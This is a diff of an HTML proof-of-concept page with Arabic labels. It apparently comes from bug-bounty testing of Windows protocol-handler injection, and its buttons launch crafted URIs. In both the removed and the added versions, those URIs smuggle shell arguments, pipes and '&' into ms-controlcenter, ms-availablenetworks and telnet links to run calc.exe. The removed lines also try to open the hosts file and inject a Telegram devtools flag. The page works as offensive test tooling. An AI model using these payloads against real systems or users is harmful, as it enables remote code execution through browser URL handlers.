@@ -2,28 +2,29 @@
 <html lang="ar">
 <head>
     <meta charset="UTF-8">
-    <title>Protocol Refiner Lab</title>
+    <title>Bounty Hunting - Protocol Injection</title>
     <style>
-        body { background: #000; color: #0f0; text-align: center; padding: 50px; font-family: monospace; }
-        .btn { padding: 15px; margin: 10px; background: red; color: white; border: none; cursor: pointer; width: 400px; }
+        body { background: #050505; color: #00ff41; font-family: 'Consolas', monospace; text-align: center; padding: 50px; }
+        .btn { padding: 15px 30px; margin: 10px; background: #222; color: #00ff41; border: 1px solid #00ff41; cursor: pointer; width: 450px; transition: 0.3s; }
+        .btn:hover { background: #00ff41; color: #000; box-shadow: 0 0 15px #00ff41; }
+        h2 { color: #ff00ff; }
     </style>
 </head>
 <body>
-    <h1>Protocol Bypass Test - v5.0</h1>
+    <h2>إثبات ثغرة التحكم في النظام (RCE Attempt)</h2>
+    <p>بما أن البروتوكولات تعمل، سنجرب الآن "كسر" سطر الأوامر:</p>
     
-    <button class="btn" onclick="run('ms-availablenetworks:C:\\Windows\\System32\\calc.exe')">1. تشغيل Calc مسار مباشر</button>
-
-    <button class="btn" onclick="run('ms-controlcenter:url=calc.exe')">2. حقن URL Parameter</button>
-    <button class="btn" onclick="run('ms-controlcenter://test%22%20%7C%20calc.exe')">3. حقن Pipe (|) مشفر</button>
-
-    <button class="btn" onclick="run('telnet://127.0.0.1%20-f%20C:/Windows/System32/drivers/etc/hosts')">4. تلنت (فتح ملف Hosts)</button>
-
-    <button class="btn" onclick="run('tg://test/ --open-devtools')">5. تيليجرام (فتح DevTools)</button>
+    <button class="btn" onclick="run('ms-controlcenter:test%22%20--shell%20calc.exe%20%22')">1. حقن Shell Argument (Calc)</button>
+    
+    <button class="btn" onclick="run('ms-availablenetworks:test' + ' '.repeat(50) + '|| calc.exe')">2. حقن Pipe عبر المسافات</button>
+    
+    <button class="btn" onclick="run('telnet://127.0.0.1%20&%20calc.exe')">3. حقن Telnet Command</button>
 
     <script>
         function run(url) {
-            console.log("🔥 محاولة اختراق: " + url);
-            window.location.href = url;
+            console.log("🚀 محاولة الحقن عبر: " + url);
+            // بنجرب نفتحها في صفحة جديدة عشان لو النظام هنج المتصفح ميفصلش
+            window.open(url, '_blank');
         }
     </script>
 </body>
